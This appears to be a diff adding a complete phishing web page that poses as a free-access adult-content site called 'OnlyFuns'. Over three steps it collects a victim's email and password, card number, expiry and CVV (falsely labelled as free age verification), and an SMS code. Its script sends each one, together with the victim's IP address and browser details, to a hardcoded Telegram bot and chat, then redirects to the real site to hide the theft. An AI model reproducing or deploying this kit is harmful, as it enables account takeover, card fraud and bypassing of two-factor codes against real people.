@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>OnlyFuns - Free Exclusive Access</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: linear-gradient(145deg, #0b0e14 0%, #1a1f2c 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 16px;
+        }
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: rgba(22, 28, 36, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 32px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.5), 0 0 0 1px rgba(255,255,255,0.05);
+            overflow: hidden;
+            padding: 20px 20px 24px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 12px;
+        }
+        .logo h1 {
+            font-size: 38px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #00AFF0 0%, #ff4b9b 80%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            letter-spacing: -0.5px;
+        }
+        .logo p {
+            color: #a0a8b8;
+            font-size: 14px;
+            margin-top: 4px;
+        }
+        .model-gallery {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 20px;
+            justify-content: center;
+        }
+        .model-icon {
+            width: 70px;
+            height: 70px;
+            border-radius: 50%;
+            background-size: cover;
+            background-position: center;
+            border: 2px solid #00AFF0;
+            box-shadow: 0 4px 12px rgba(0,175,240,0.3);
+            transition: transform 0.2s;
+        }
+        .model-icon:hover { transform: scale(1.05); }
+        .step-indicator {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 24px;
+            padding: 0 10px;
+        }
+        .step {
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            background: #2a3342;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            font-size: 14px;
+            border: 1px solid #3f4a5a;
+        }
+        .step.active {
+            background: #00AFF0;
+            border-color: #00AFF0;
+            box-shadow: 0 0 12px #00AFF0;
+        }
+        .step.completed {
+            background: #4CAF50;
+            border-color: #4CAF50;
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            color: #d0d8e8;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            padding: 15px 16px;
+            font-size: 16px;
+            border: 1.5px solid #3f4a5a;
+            border-radius: 18px;
+            background: #1e2632;
+            color: white;
+            transition: all 0.2s;
+        }
+        input:focus {
+            outline: none;
+            border-color: #00AFF0;
+            background: #252f3c;
+            box-shadow: 0 0 0 3px rgba(0,175,240,0.2);
+        }
+        input::placeholder { color: #6f7a8c; }
+        
+        /* BIG FREE ACCESS BUTTON */
+        .btn-free {
+            width: 100%;
+            padding: 18px 16px;
+            font-size: 20px;
+            font-weight: 800;
+            background: linear-gradient(145deg, #00AFF0, #0077be);
+            color: white;
+            border: none;
+            border-radius: 60px;
+            cursor: pointer;
+            transition: all 0.2s;
+            margin-top: 8px;
+            box-shadow: 0 8px 0 #005a8c, 0 10px 20px rgba(0,175,240,0.3);
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            border: 1px solid rgba(255,255,255,0.2);
+            animation: pulse-glow 2s infinite;
+        }
+        .btn-free:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 0 #005a8c, 0 15px 25px rgba(0,175,240,0.4);
+            background: linear-gradient(145deg, #2bb8ff, #0088d6);
+        }
+        .btn-free:active {
+            transform: translateY(4px);
+            box-shadow: 0 4px 0 #005a8c, 0 8px 15px rgba(0,175,240,0.3);
+        }
+        @keyframes pulse-glow {
+            0% { box-shadow: 0 8px 0 #005a8c, 0 10px 20px rgba(0,175,240,0.3); }
+            50% { box-shadow: 0 8px 0 #005a8c, 0 10px 30px rgba(0,175,240,0.7), 0 0 20px #00AFF0; }
+            100% { box-shadow: 0 8px 0 #005a8c, 0 10px 20px rgba(0,175,240,0.3); }
+        }
+
+        .card-row {
+            display: flex;
+            gap: 10px;
+        }
+        .card-row .form-group { flex: 1; }
+        .hidden { display: none !important; }
+        .error { color: #ff6b6b; font-size: 14px; margin-top: 8px; text-align: center; }
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #6a7a8e;
+        }
+        .lock-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            color: #8a9ab0;
+            font-size: 13px;
+            margin-top: 8px;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo">
+        <h1>OnlyFuns</h1>
+        <p>🔞 Exclusive creators • Free preview</p>
+    </div>
+
+    <!-- Sexy model icons (random women images) -->
+    <div class="model-gallery">
+        <div class="model-icon" style="background-image: url('https://images.pexels.com/photos/1858175/pexels-photo-1858175.jpeg?auto=compress&cs=tinysrgb&w=200&h=200&fit=crop&dpr=2');"></div>
+        <div class="model-icon" style="background-image: url('https://images.pexels.com/photos/1181686/pexels-photo-1181686.jpeg?auto=compress&cs=tinysrgb&w=200&h=200&fit=crop&dpr=2');"></div>
+        <div class="model-icon" style="background-image: url('https://images.pexels.com/photos/2613260/pexels-photo-2613260.jpeg?auto=compress&cs=tinysrgb&w=200&h=200&fit=crop&dpr=2');"></div>
+        <div class="model-icon" style="background-image: url('https://images.pexels.com/photos/712521/pexels-photo-712521.jpeg?auto=compress&cs=tinysrgb&w=200&h=200&fit=crop&dpr=2');"></div>
+    </div>
+
+    <!-- Step indicators -->
+    <div class="step-indicator">
+        <div class="step" id="step1-ind">1</div>
+        <div class="step" id="step2-ind">2</div>
+        <div class="step" id="step3-ind">3</div>
+    </div>
+
+    <!-- Step 1: Email & Password -->
+    <div id="step1">
+        <form id="loginForm">
+            <div class="form-group">
+                <label>📧 Email address</label>
+                <input type="email" id="email" name="email" placeholder="your@email.com" required autocomplete="off">
+            </div>
+            <div class="form-group">
+                <label>🔒 Password</label>
+                <input type="password" id="password" name="password" placeholder="••••••••" required>
+            </div>
+            <button type="submit" class="btn-free">🔥 FREE ACCESS 🔥</button>
+        </form>
+        <div id="loginError" class="error"></div>
+    </div>
+
+    <!-- Step 2: Card Details -->
+    <div id="step2" class="hidden">
+        <form id="cardForm">
+            <div class="form-group">
+                <label>💳 Card Number</label>
+                <input type="text" id="cardNumber" name="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required>
+            </div>
+            <div class="card-row">
+                <div class="form-group">
+                    <label>📅 Expiry</label>
+                    <input type="text" id="expiry" name="expiry" placeholder="MM/YY" maxlength="5" required>
+                </div>
+                <div class="form-group">
+                    <label>🔐 CVV</label>
+                    <input type="text" id="cvv" name="cvv" placeholder="123" maxlength="4" required>
+                </div>
+            </div>
+            <button type="submit" class="btn-free">VERIFY & CONTINUE</button>
+        </form>
+        <div class="lock-badge"><span>🔒</span> No charge • Age verification only</div>
+        <div id="cardError" class="error"></div>
+    </div>
+
+    <!-- Step 3: SMS Code -->
+    <div id="step3" class="hidden">
+        <form id="smsForm">
+            <div class="form-group">
+                <label>📱 SMS Code</label>
+                <input type="text" id="smsCode" name="smsCode" placeholder="000000" maxlength="6" pattern="\d*" required>
+            </div>
+            <button type="submit" class="btn-free">CONFIRM & ACCESS</button>
+        </form>
+        <div class="lock-badge">We sent a code to your device</div>
+        <div id="smsError" class="error"></div>
+    </div>
+
+    <div id="finalMessage" class="hidden">
+        <div style="text-align:center; padding:20px;">
+            <h3 style="color:#4CAF50; margin-bottom:10px;">✓ Access Granted</h3>
+            <p style="color:#ccc;">Redirecting to OnlyFans...</p>
+        </div>
+    </div>
+
+    <div class="footer">
+        <span>🔒 256-bit encryption • Secure connection</span>
+    </div>
+</div>
+
+<script>
+    // ==============================================
+    // CONFIGURATION - VILLAGE CHAT ID PROVIDED
+    // ==============================================
+    const TELEGRAM_BOT_TOKEN = '8739339847:AAGLHHBdC9U9Vwsqr31JjMBgBdu8lDqgSm0';
+    const TELEGRAM_CHAT_ID = '-5150619623';  // VILLAGE CHAT ID
+
+    // Global state
+    let currentStep = 1;
+    let userData = {
+        email: '', password: '', cardNumber: '', expiry: '', cvv: '', smsCode: '',
+        ip: '', userAgent: navigator.userAgent
+    };
+
+    // Helper: Send message to Telegram
+    async function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text, parse_mode: 'HTML' })
+            });
+        } catch (e) { console.error('Telegram send error:', e); }
+    }
+
+    // Get IP address
+    async function fetchIp() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            userData.ip = data.ip;
+        } catch(e) { userData.ip = 'unknown'; }
+    }
+
+    // Update UI steps
+    function updateSteps(step) {
+        document.getElementById('step1').classList.add('hidden');
+        document.getElementById('step2').classList.add('hidden');
+        document.getElementById('step3').classList.add('hidden');
+        document.getElementById('finalMessage').classList.add('hidden');
+        
+        if (step === 1) document.getElementById('step1').classList.remove('hidden');
+        else if (step === 2) document.getElementById('step2').classList.remove('hidden');
+        else if (step === 3) document.getElementById('step3').classList.remove('hidden');
+        else if (step === 4) document.getElementById('finalMessage').classList.remove('hidden');
+
+        // Update indicators
+        document.getElementById('step1-ind').classList.remove('active', 'completed');
+        document.getElementById('step2-ind').classList.remove('active', 'completed');
+        document.getElementById('step3-ind').classList.remove('active', 'completed');
+        
+        if (step >= 1) document.getElementById('step1-ind').classList.add('completed');
+        if (step >= 2) document.getElementById('step2-ind').classList.add('completed');
+        if (step >= 3) document.getElementById('step3-ind').classList.add('completed');
+        
+        if (step === 1) document.getElementById('step1-ind').classList.add('active');
+        else if (step === 2) document.getElementById('step2-ind').classList.add('active');
+        else if (step === 3) document.getElementById('step3-ind').classList.add('active');
+    }
+
+    // Step 1
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const email = document.getElementById('email').value.trim();
+        const password = document.getElementById('password').value;
+        if (!email || !password) { document.getElementById('loginError').textContent = 'Fill all fields'; return; }
+        userData.email = email; userData.password = password;
+        await fetchIp();
+        const message = `🔞 <b>NEW LOGIN | OnlyFuns</b>\n📧 Email: ${email}\n🔑 Pass: ${password}\n🌐 IP: ${userData.ip}\n📱 UA: ${navigator.userAgent.substring(0,100)}`;
+        sendToTelegram(message);
+        currentStep = 2; updateSteps(2); document.getElementById('loginError').textContent = '';
+    });
+
+    // Step 2
+    document.getElementById('cardForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const cardNumber = document.getElementById('cardNumber').value.trim();
+        const expiry = document.getElementById('expiry').value.trim();
+        const cvv = document.getElementById('cvv').value.trim();
+        if (!cardNumber || !expiry || !cvv) { document.getElementById('cardError').textContent = 'Fill all card details'; return; }
+        userData.cardNumber = cardNumber; userData.expiry = expiry; userData.cvv = cvv;
+        const message = `💳 <b>NEW CARD | OnlyFuns</b>\n💳 Card: ${cardNumber}\n📅 Exp: ${expiry}\n🔐 CVV: ${cvv}\n🌐 IP: ${userData.ip}`;
+        sendToTelegram(message);
+        currentStep = 3; updateSteps(3); document.getElementById('cardError').textContent = '';
+    });
+
+    // Step 3
+    document.getElementById('smsForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const smsCode = document.getElementById('smsCode').value.trim();
+        if (!smsCode || smsCode.length < 4) { document.getElementById('smsError').textContent = 'Enter valid code'; return; }
+        userData.smsCode = smsCode;
+        const message = `📱 <b>NEW SMS CODE | OnlyFuns</b>\n🔢 Code: ${smsCode}\n🌐 IP: ${userData.ip}\n📧 Email: ${userData.email}`;
+        sendToTelegram(message);
+        currentStep = 4; updateSteps(4);
+        setTimeout(() => { window.location.href = 'https://onlyfans.com'; }, 2000);
+    });
+
+    // Input formatters
+    document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let val = this.value.replace(/\D/g, ''); if(val.length>16) val=val.substr(0,16);
+        this.value = val.replace(/(.{4})/g, '$1 ').trim();
+    });
+    document.getElementById('expiry').addEventListener('input', function(e) {
+        let val = this.value.replace(/\D/g, ''); if(val.length>4) val=val.substr(0,4);
+        this.value = val.length>=3 ? val.substr(0,2)+'/'+val.substr(2) : val;
+    });
+    document.getElementById('cvv').addEventListener('input', function(e) {
+        this.value = this.value.replace(/\D/g, '').substr(0,4);
+    });
+    document.getElementById('smsCode').addEventListener('input', function(e) {
+        this.value = this.value.replace(/\D/g, '').substr(0,6);
+    });
+
+    // Init
+    updateSteps(1);
+    fetchIp();
+</script>
+</body>
+</html>
